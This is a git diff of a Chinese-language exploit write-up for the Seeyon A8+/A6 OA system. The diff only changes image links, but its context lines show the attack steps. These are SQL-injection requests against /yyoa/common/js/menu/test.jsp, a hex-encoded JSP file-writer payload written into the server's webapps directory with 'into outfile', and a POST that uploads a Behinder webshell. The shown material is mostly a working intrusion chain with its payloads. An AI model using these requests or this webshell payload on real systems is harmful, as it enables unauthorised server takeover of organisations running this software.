@@ -14,11 +14,11 @@ title="致远A8+协同管理软件.A6"
 http://xxx.xxx.xxx.xxx/yyoa/common/js/menu/test.jsp?doType=101&S1=(SELECT%20database())
 ```
 
-![[CleanShot2024-09-21at20.06.17@2x.png]]
+![](images/CleanShot2024-09-21at20.06.17@2x.png)
 
 返回了当前使用的数据库, 要想写入shell需要知道写入的路径
 
-![[CleanShot2024-09-21at20.06.52@2x.png]]
+![](images/CleanShot2024-09-21at20.06.52@2x.png)
 
 这里得到路径
 ```
@@ -39,13 +39,13 @@ HEX编码
 /yyoa/common/js/menu/test.jsp?doType=101&S1=select%20unhex(%273C25696628726571756573742E676574506172616D657465722822662229213D6E756C6C29286E6577206A6176612E696F2E46696C654F757470757453747265616D286170706C69636174696F6E2E6765745265616C5061746828225C22292B726571756573742E676574506172616D65746572282266222929292E777269746528726571756573742E676574506172616D6574657228227422292E67657442797465732829293B253E%27)%20%20into%20outfile%20%27E:/Program Files/UFseeyon/OA/tomcat/webapps/yyoa/test_upload.jsp%27
 ```
 
-![[CleanShot2024-09-21at20.08.04@2x.png]]
+![](images/CleanShot2024-09-21at20.08.04@2x.png)
 
 显示上图则上传成功，访问 test_upload.jsp 为空白不报错页面不存在就是上传成功
 
 在发送请求包上传webshell，这里上传冰蝎
 
-![[CleanShot2024-09-21at20.08.35@2x.png]]
+![](images/CleanShot2024-09-21at20.08.35@2x.png)
 
 ```
 POST /yyoa/peiqi_upload.jsp?f=testwebshell.jsp
